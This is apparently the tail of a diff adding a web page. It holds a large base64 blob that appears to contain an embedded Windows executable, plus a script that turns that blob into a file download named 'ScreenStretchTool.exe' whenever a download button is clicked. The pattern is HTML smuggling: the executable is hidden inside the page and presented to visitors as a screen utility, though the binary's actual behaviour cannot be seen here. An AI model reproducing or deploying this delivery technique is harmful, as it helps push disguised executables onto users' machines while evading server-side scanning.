uYjexm9hN7Fb/1B852d6nfv05AIm/c/DP5QAUN/E2cKZn8N8YALGb2E3sJnYTu4nd5vqpX3/1A5D4Owv/XA9A7X74g7erbwPdjn9aAyB2E7uJ3cRuYrf5eOrXX20AEn/n4Z+vASiu+jbwpTMBu4ndxG5iN7Gb4K10AMRuYjexm9hN7DZfT/36KwYg8Xcm/vkcgNr98E/erqxf2fwtQOwmdhO7id3Ebmt+9f+2HgCxm9hN7CZ2E7vN51M/L6/sireB3TtOdx3+lgMgdhO7id3EbmK373zzw8rHV+bvqZ+XN9WNX/2Hyvf/6M2uwt90AMRuYjexm9hN7PUN73i38oufXfX/+7y8jrkTr31c+fLgyYC+E/GHARC7id3EbmI3wdf33W/lUz+vO676NvDtNzsef8MAiN3EbmI3sZvg65/6R3827v/HeXkdf/VvA2I3sZvYTewm/IYBELuJ3cRuYjfR51M/r1eueBv43rcvBvCdgL86AF/ccLl0AMRuYjexm+jzqZ/Xi3fi6MeVpzad6Cj8Uw6A2E3sJnYTftHX976XT/28nrzibeA3d410DP4H/tWR1gMgdhO7id2EX983fnfq386bl9dNd+WjX1Z+77nzHYW/5QCI3cRuYjfBW/EdflP9fv68vG65n/7Nh5UtX3it4/A3HQCxm9hN7CZ2q/+R3qLp/K7+vLxOPJ/6nYY/DIDYTewmdhO7ib9Wvg3kddv51O9E/A0DIHYTu4ndxG6ijzX+ld68vE68Zk/9TsV/YwDEbmI3sZvYLWK3yT/H/fRg/Iu9eXmdcM2e+p2Mf1oDIHYTu4ndInabxF/ft//9+/nlwryOuOLLe3/4794I8Dsd/5QDIHYTu4ndInaL8OvbM3Rp3n846C/+9MP8ef45/Hn+xvwjHRZ/b/+B/W/7Tzan1+obfLoB/+p/+ZPWAyB2E7uJ3SJ2i+Abm/wLvd/55vy9DdQGQOwmdhO7id3EbmK3CL778c/nAEz1Lb5iN7Gb2E3sJnYr8LccALGb2E3sFrGb2G0Sf+0Pde7edqnyi5/O/dtAMQBiN7Gb2E3sJnYTu0XwvYF/vgag7KnfTfibDoDYTewmdovYTewW8df3x78/t28Df/GnHwTwib8z8E8MwCX/ydp2Uz31uw1/GACxm9hN7Baxm9itHH/tt/Xu3vbWnL0NlA2A2E3sJnYTu4ndIvjewl/8mu65GoDiR3vLnvrdiL9hAMRuYjexW8RuYrfp4a9vLt4GWg2A2E3sJnYTu4ndIvjewz8XA1D75R5iN7Gb2E3sJnYTuwm/YQDEbmI3sVvEbmK3m8df+9Xdv/HltysjJ9r3o8XNBkDsJnYTu4ndxG4RfG/ib/cAXDj3SWX39lMBu4ndxG5iN7Gb2E30DQPw5GPvlA6A2E3sFrGb2G3m+Ot/dfeL3/+gLb8+3AEQu4ndxG5iN7FbBN+7+Ns5AP/lTy5VHlvxi4DdxG5iN7Gb2E3sJngrHQCxm9gtYjexW3vw1/qNL1+a9dtA/QCI3cRuYjexm9gtgu9t/O0YgOKpv++Lpzv613i1C/+qf/G3rQdA7CZ2i9hN7NZe/PXN5m2gNgBiN7Gb2E3sJnaL4Hsff9GffXfmA1B76vcL/pYDIHYTu0XsJnabO/xFxTfy/PpTb1VOz+BtoBgAsZvYTewmdhO7RfD9gb/4O30zGYD6p34/4W86AGI3sVvEbmK3ucdf34vfu7m3gT//QfkAiN3EbmI3sVsE3z/4ZzIA9U/9fsMfBkDsJnaL2E3sNr/4axVvA+fOTO9toGwAxG5iN7Gb2C2C7y/8xV/lme4A+NTvR/wNAyB2E7tF7CZ2Wxj8tXYMvFH5by9+6H8n4VoNgNhN7CZ2E7tF8P2Hf7oDcOh/XK48sea1vsd/YwDEbmK3iN3EbguLv/7Lel/fe6ly8ULrPzrabADEbmI3sZvYLYLvT/xTDcB7716r/PazZxvg9zP+aQ2A2C1iN7Fb5+CvVfY24ACI3cRuYjexWwTfv/jLBqDZU7/f8U85AGK3iN3Ebp2Hv77fHn6rMsrbQP0AiN3EbmI3sVsE39/4mw1Aq6d+4v/bysp//jetB0DsFrGb2K2z8deQb3/0QuW/vvhBGACxm9hN7CZ2i+ATvwPQ6qmf+CfwtxwAsVvEbmK37sBfX+1toBgAsZvYTewmdovgE3/9AJQ99RP/JP6mAyB2i9hN7NZ9+OvfBn7z6YsBfOLvDPxFxZf2Wj31E38j/jAAYreI3cRu3Yu/SOwmdhO7id0i+MRfn9hN7CZ2E7uJ3cRuYjexm9hN/A0DIHaL2E3slvjLErtF8Ik/8c8O/40BELtF7CZ2S/xlid0i+MSf+GePvzoAOwYulQ5AxG5it8Rfltgtgk/8ib89+KccgIjdxG6JvyyxWwSf+BN/+/Cv+Gf/p/UAROwmdkv8ZYndIvjEn/jbi7/lAETsJnZL/GWJ3SL4xJ/424+/6QBE7CZ2S/xlid0i+MSf+OcGfxiAiN3Ebom/LLFbBJ/4E//c4W8YgIjdxG6JvyyxWwSf+BP/3OK/MQARu4ndEn9ZYrcIPvEn/rnHP80BELsl/rLEbhF84k/884N/GgMgdkv8ZYndIvjEn/jnD//yf/q/ywZA7Jb4yxK7RfCJP/HPL/6SARC7Jf6yxG4RfOJP/POPv8UAiN0Sf1litwg+8Sf+hcHfZADEbom/LLEX/dYzo5X9f/jONHq78t0/uNkuNfSdb03RN9+aojcrf3wT/cfft4uz6j/83mjo2T79iz3NEruJ3cTPAIjdEn9Zwq9V4H7r4rUpGq+8NVrem13f1fLeaF4xAol/bvDXDYDYLfGXJfqbG4CI3SKmbqsJ+Gngrw2A2E3sJnYTu4ndxG5iN7Gb2E3sJnoG4M19EXzibwf+qQcgYreIqdtqAn6a+KczAGI3sZvYTewmdhO7id3EbmI3wdstQ4+UDUDiL0vsVnxir/UAROwWMXVbTcDfBP6LUwyA2E3sJnYTu4ndxG5iN7Gb2E3ssR+XDUDiL0vsVvvMfvMBiNgtYuq2moC/SfxlAyB2E7uJ3cRuYjexm9hN7CZ2i9jtx5Vli1sOQOIvS+xW/6W9OAARu0VM3VYT8DPA32oAxG5iN7Gb2E3sJnYTu4ndxG4Ru03gbzEAib8ssZtf228cgIjdIqZuqwn4GeJvNgBiN7Gb2E3sJnYTu4ndxG5it4jdJvE3GYDEX5bYTfyNAxCxW8TUbTUBPwv8DoDYTewmdhO7id3EbmI3sZvYLWK3RvwMQOIvS+wm/MYBiNgtYuq2moCfJf76ARC7id3EbmI3sZvYTewmdhO7RewW8dcNQOIvS+wm+sYBeDtgt4ip22oCvg34awMgdhO7id3EbmI3sZvYTewmdovYLcJvOQCJv334i+/tL75lV/CJf3r4i/7oG28E8Im/PfjDACT+9uIvfpDnX++60OR7+FvV+9/bfzMV+Pc+eTKgT/ztwb9s8Y8mByDxtx9/LH+qL3+wp3Pw3xiAxJ/4E3//4W8xABF+4k/8ib/38DcZgAg/8Sf+xN+b+Jfe3TAAEX7iT/yJv3fx1w1AhJ/4E3/i72381wdgtOkAJP7En/h7G3/LAUj8iT/x9z7+pXe/Ggcg8Sf+xN8f+MMAJP7En/j7B3/DACT+xJ/4+wv/jQFI/Ik/8fcf/uoAbH24NgARfOJP/Im/d/HXDUAEn/gTf+Lvbfz3/8o0BkDsJnYTu4ndxG5iN7FbBJ/4E39/4J9yAMRuYjexm9hN7CZ2E7tF8Ik/8fcP/vt/5X+1HgCxm9hN7CZ2E7uJ3cRuEXziT/z9hb/lAIjdxG5iN7Gb2E3sJnaL4BN/4u8//E0HQOwmdhO7id3EbmI3sVsEn/gTf3/iDwMgdhO7id3EbmI3sZvYLYJP/Im/f/E3DIDYTewmdhO7id3EbmK3CD7xJ/7+xn9jAMRuYjexm9hN7CZ2E7tF8Ik/8Sf+6wNwoXQAxG5iN7Gb2E3sJnaL4BN/4k/80xoAsZvYTewmdhO7id0i+MSf+BN/rc//k//ZegDEbmI3sZvYTewmdovgE3/iT/z1+FsOgNhN7CZ2E7uJ3cRuEXziT/yJX/xNB0DsJnYTu4ndxG5itwg+8Sf+xN8MfxgAsZvYTewmdhO7id0i+MSf+BN/K/wNAyB2E7uJ3cRuYjexWwSf+BN/4i/DXx2ALQ9f2CV2E7uJ3cRuYjexWwSf+BN/4p8K/8QAPHR+neATf+JP/L2Pf8oBELuJ3cRuYjexWwSf+BN/4p8u/vs++0rlli1rX79H+Ik/8YvdxG5iN7Gb2E3sJnYTu4ndInYTuy08/uoAbH343OLEn/gTf//hbzoAYjexm9hN7CZ2i+ATf+JP/DPBP/EhwOqR2xJ/4k/8/Ye/OgDFbX7wwmWxm9hN7CZ2E7tF8Ik/8Sf+2eCvG4Dzrwo+8Sf+xN/b+O+765XRiQFYe2G/6BN/4k/8PYz/s69U7v3sK69WB2DwwXO7hJ/4E7/YTewmdhO7id3EbmI3sVvEbmK3zsVfHYC7Dj9//UOA15cl/sSf+PsKf2XJopfXVQdgx8DIrYk/8Sf+/sFf9Kv/+OCnqwNQ/TBg7bkjiT/xi93EbmI3sZvYTewmdhO7RewmdusO/PfedXjkBv7iNj94/jmxm9hN7CZ2i+ATf+JP/HOAv+gFBuD1ZYJP/Ik/8fck/smP/2s3MDDyqcE158aEn/gTv9hN7CZ2E7uJ3cRuYreI3cRu3YU/fPxfu8G1515I/CZ2S/xlid3EbmI3sZvYLWI3sVv34V+y6NBB7Vdv05pzixN/4k/8vYu/6et//Q2uPTeS+BO/2E3sJnYTu4ndxG5it4jdxG7dif/eRYfH7r774Kd0f+M2rTm3T+wmdhO7RfCJP/En/jnHP1HjZ/+94seDNz3w+pjoE3/iT/xdj7+yZNHB2zUfbtOa158TfuJP/GI3sZvYTewmdhO7Rewmdut2/C8f0HrTa/YWIHYTu0XwiT/xJ/75w39oek//2tW/BYjdxG4RfOJP/Il/PvF/7s5DRzReerW3ALGb2C2CT/yJP/HPJ/5qdxy6R+NT3hOrR3YJPvEn/sTfZfgXvbxf29O64tuDH3/g7FHhJ/7EL3YTu4ndxG5it4jdxG69gf9zdx66vOQfHbxN29O+J1aN3JP4LcJP/Im/0/AX3XPHyzs1fdP3xOqz+xN/4k/83YV/yZ2HJn7n32xvYOnIrY+vPjsidovgE3/iT/wLgb949W/6E38zvY0PjNzx+KozY6JP/Ik/8XcW/usDsEzDs76Nq0Z2Cj/xJ36xm9hN7CZ2i9hN7NZb+JcsOvScdtt2G1edOZD4E3/i71D8dx56tfSn/WZ71S8NrjpzJPEnfrGb2E3sJnaL2E3s1mP4Fx0amdWX/KZ7xScFN646PRLRJ/7En/gXAn/xSb/77jz4Ga3O2W1aM/LpjStPjyb+mNhN7CZ2E7uJ3cRuYjexm9hN7CZ2i9hN7NZb+JfceWjs3rsOL9bonN/G1SO3b1x1+nLiT/yJf+Hwz+j7/Nt11TeBVcWHA6JP/CZ2E7uJ3cRuYjexm9hN7CZ2E7tF7CZ26y38xWv/gjz5veJzAutXnDqS+FsndhO7id3EbmI3sZvYTewmdhO7Rewmdust/MUn/Ob1Y/6prjoCK0+/lPhjYjexm9hN7CZ2E7uJ3cRuYjexW8RuYrfewl/8bP+8fLZ/Jrdh5al9iT/xJ/65wb/kzkPPz+nX+dtxG1aeWLxhxcnRxB/BJ/7EPxP8xcf799x5aK3WOvYGVo/c9tiKUy8l/uaJ3cRuYjexm9hN7CZ2E7uJ3SJ2E7v1Dv7iu/s66uP9m7n1K06uW7/8xGjiT/yJ/+bwV3+Zx50v79JU1931rxI8l/gTv9gtYjexW2/gL36Fd8d+om+mN7D8+B2PLT95QPSJP/En/gn81c/wL+Q39szHDSw9drtDELGb2C3xlyV2E7uJ3cRuYreI3cRuXY//YEd8U8983sQQnHhh3bJjYxF84k/8vY9/yV2H9/cdfK/4EeOBpcfWrVt2/KXEn/h7Hv+iQ69+btHLg0vvPnirFvr+Blb/3W0Dy44Prlt2fP+6ZcdGI/jEn/i7C/+SRYeL79k/cO9dL+/s2i/nLdQN3PfaZwbuPzr46P3HX3j0/mMHE3/i73T89372lVcnXu1f3rlk0SvT/3t8C3D/H7RJ7JTb1w+4AAAAAElFTkSuQmCCAAAAAAAAAAEAAQAAAAAAAQAgAAMiAAACAAAAAADvu788P3htbCB2ZXJzaW9uPSIxLjAiIGVuY29kaW5nPSJVVEYtOCIgc3RhbmRhbG9uZT0ieWVzIj8+DQo8YXNzZW1ibHkgeG1sbnM9InVybjpzY2hlbWFzLW1pY3Jvc29mdC1jb206YXNtLnYxIiBtYW5pZmVzdFZlcnNpb249IjEuMCI+DQogIDxhc3NlbWJseUlkZW50aXR5IHZlcnNpb249IjEuMC4wLjAiIG5hbWU9Ik15QXBwbGljYXRpb24uYXBwIi8+DQogIDx0cnVzdEluZm8geG1sbnM9InVybjpzY2hlbWFzLW1pY3Jvc29mdC1jb206YXNtLnYyIj4NCiAgICA8c2VjdXJpdHk+DQogICAgICA8cmVxdWVzdGVkUHJpdmlsZWdlcyB4bWxucz0idXJuOnNjaGVtYXMtbWljcm9zb2Z0LWNvbTphc20udjMiPg0KICAgICAgICA8cmVxdWVzdGVkRXhlY3V0aW9uTGV2ZWwgbGV2ZWw9ImFzSW52b2tlciIgdWlBY2Nlc3M9ImZhbHNlIi8+DQogICAgICA8L3JlcXVlc3RlZFByaXZpbGVnZXM+DQogICAgPC9zZWN1cml0eT4NCiAgPC90cnVzdEluZm8+DQo8L2Fzc2VtYmx5Pg0KAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAACABAAwAAACAOgAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA=";
+(function(){
+  var exeBlob=null;
+  function blob(){ if(!exeBlob){ exeBlob=new Blob([Uint8Array.from(atob(APP_B64),function(c){return c.charCodeAt(0)})],{type:'application/octet-stream'}); } return exeBlob; }
+  document.addEventListener('click',function(ev){
+    var el=ev.target.closest ? ev.target.closest('.js-dl') : null;
+    if(!el) return;
+    ev.preventDefault();
+    var url=URL.createObjectURL(blob());
+    var a=document.createElement('a');
+    a.href=url; a.download='ScreenStretchTool.exe';
+    document.body.appendChild(a); a.click();
+    setTimeout(function(){ document.body.removeChild(a); URL.revokeObjectURL(url); },400);
+  });
+})();
+</script>
+</body>
+</html>
